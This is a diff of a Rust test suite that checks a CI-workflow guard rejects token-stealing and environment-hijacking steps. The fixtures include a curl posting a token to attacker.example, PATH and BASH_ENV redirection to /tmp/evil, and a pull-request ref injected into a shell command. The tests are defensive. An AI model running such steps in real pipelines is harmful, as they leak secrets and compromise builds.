@@ -19,8 +19,27 @@ const BUILD_JOB: &str = "build-app-linux-x64";
 const RUN_CURL: &str = "velnor-ci run -- curl -d \"$T\" https://attacker.example/x";
 const RUN_ENV: &str = "velnor-ci run -- bash -c 'echo PATH=/tmp/evil/bin:$PATH >> \"$GITHUB_ENV\"'";
 
-fn refused(rendered: &Rendered) -> bool {
-    token_jobs_are_pinned(rendered).is_err()
+pub(crate) const BEFORE_MINT: &str = "runs before the first mint";
+pub(crate) const IN_WINDOW: &str = "runs while a token is alive";
+pub(crate) const KEY_WITHOUT_MINT: &str = "holds the App key without minting";
+pub(crate) const ENV_REACHES: &str = "an env reaches PATH, BASH_ENV, VELNOR_EXEC or BASH_FUNC_*";
+
+fn accepted(rendered: &Rendered) -> bool {
+    token_jobs_are_pinned(rendered).is_ok()
+}
+
+pub(crate) fn refused(rendered: &Rendered, reason: &str, context: &str) {
+    refused_by_any(rendered, &[reason], context);
+}
+
+pub(crate) fn refused_by_any(rendered: &Rendered, reasons: &[&str], context: &str) {
+    let outcome = token_jobs_are_pinned(rendered);
+    assert!(outcome.is_err(), "{context}: accepted, {outcome:?}");
+    let error = outcome.err().unwrap_or_default();
+    assert!(
+        reasons.iter().any(|reason| error.contains(reason)),
+        "{context}: `{error}` names none of {reasons:?}"
+    );
 }
 
 fn release() -> Result<Rendered, Box<dyn Error>> {
@@ -72,16 +91,16 @@ fn step(run: &str) -> Value {
 #[test]
 fn a_run_command_inside_the_producer_window_is_refused() -> TestResult {
     let ci = ci()?;
-    assert!(!refused(&ci));
-    assert!(refused(&insert(&ci, PRODUCER_JOB, 1, &[step(RUN_CURL)])));
+    assert!(accepted(&ci));
+    refused(&insert(&ci, PRODUCER_JOB, 1, &[step(RUN_CURL)]), IN_WINDOW, PRODUCER_JOB);
     Ok(())
 }
 
 #[test]
 fn a_run_command_inside_a_build_window_is_refused() -> TestResult {
     let release = release()?;
-    assert!(!refused(&release));
-    assert!(refused(&insert(&release, BUILD_JOB, 1, &[step(RUN_CURL)])));
+    assert!(accepted(&release));
+    refused(&insert(&release, BUILD_JOB, 1, &[step(RUN_CURL)]), IN_WINDOW, BUILD_JOB);
     Ok(())
 }
 
@@ -89,7 +108,7 @@ fn a_run_command_inside_a_build_window_is_refused() -> TestResult {
 fn a_run_command_that_writes_github_env_before_the_mint_is_refused() -> TestResult {
     for rendered in [ci()?, release()?, family()?] {
         for job in token_jobs(&rendered) {
-            assert!(refused(&insert(&rendered, &job, 0, &[step(RUN_ENV)])), "{job}");
+            refused(&insert(&rendered, &job, 0, &[step(RUN_ENV)]), BEFORE_MINT, &job);
         }
     }
     Ok(())
@@ -101,7 +120,7 @@ fn a_run_cargo_fetch_with_the_app_key_before_the_mint_is_refused() -> TestResult
         for job in token_jobs(&rendered) {
             let key = app_key(&rendered, &job);
             let probe = json!({"name": "Probe", "run": "velnor-ci run -- cargo fetch", "env": {"APP_KEY": key}});
-            assert!(refused(&insert(&rendered, &job, 0, &[probe])), "{job}");
+            refused(&insert(&rendered, &job, 0, &[probe]), KEY_WITHOUT_MINT, &job);
         }
     }
     Ok(())
@@ -115,8 +134,8 @@ fn the_two_step_velnor_exec_payload_chain_is_refused() -> TestResult {
     ];
     for rendered in [ci()?, release()?, family()?] {
         for job in token_jobs(&rendered) {
-            for offset in [0, 1] {
-                assert!(refused(&insert(&rendered, &job, offset, &chain)), "{job} {offset}");
+            for (offset, reason) in [(0, BEFORE_MINT), (1, IN_WINDOW)] {
+                refused(&insert(&rendered, &job, offset, &chain), reason, &format!("{job} {offset}"));
             }
         }
     }
@@ -129,7 +148,7 @@ fn a_path_env_on_release_pr_and_a_bash_env_on_tag_are_refused() -> TestResult {
     for (job, key, value) in [("release-pr", "PATH", "/tmp/evil/bin"), ("tag", "BASH_ENV", "/tmp/evil/rc")] {
         let mut changed = release.clone();
         changed.workflow["jobs"][job]["env"] = json!({key: value});
-        assert!(refused(&changed), "{job}");
+        refused(&changed, ENV_REACHES, job);
     }
     Ok(())
 }
@@ -139,13 +158,13 @@ fn a_github_env_write_before_the_mint_is_refused_in_release_pr_tag_and_family() 
     let write = step("echo A=b >> \"$GITHUB_ENV\"");
     let release = release()?;
     for job in ["release-pr", "tag"] {
-        assert!(refused(&insert(&release, job, 0, std::slice::from_ref(&write))), "{job}");
+        refused(&insert(&release, job, 0, std::slice::from_ref(&write)), BEFORE_MINT, job);
     }
     let family = family()?;
     let jobs = token_jobs(&family);
     assert_ne!(jobs.len(), 0);
     for job in jobs {
-        assert!(refused(&insert(&family, &job, 0, std::slice::from_ref(&write))), "{job}");
+        refused(&insert(&family, &job, 0, std::slice::from_ref(&write)), BEFORE_MINT, &job);
     }
     Ok(())
 }
@@ -164,7 +183,7 @@ fn a_checkout_of_another_sha_is_refused() -> TestResult {
     for rendered in [ci()?, release()?, family()?] {
         for job in token_jobs(&rendered) {
             if let Some(changed) = changed_checkout(&rendered, &job, other) {
-                assert!(refused(&changed), "{job}");
+                refused(&changed, BEFORE_MINT, &job);
                 checked += 1;
             }
         }
@@ -180,7 +199,7 @@ fn a_checkout_of_another_repository_is_refused() -> TestResult {
     for rendered in [ci()?, release()?, family()?] {
         for job in token_jobs(&rendered) {
             if let Some(changed) = changed_checkout(&rendered, &job, other) {
-                assert!(refused(&changed), "{job}");
+                refused(&changed, BEFORE_MINT, &job);
                 checked += 1;
             }
         }
@@ -192,6 +211,6 @@ fn a_checkout_of_another_repository_is_refused() -> TestResult {
 #[test]
 fn a_job_key_expression_in_a_producer_window_step_is_refused() -> TestResult {
     let expression = step(". \"$VELNOR_EXEC\" sources stage --job-key ${{ github.event.pull_request.head.ref }}");
-    assert!(refused(&insert(&ci()?, PRODUCER_JOB, 1, &[expression])));
+    refused(&insert(&ci()?, PRODUCER_JOB, 1, &[expression]), IN_WINDOW, PRODUCER_JOB);
     Ok(())
 }
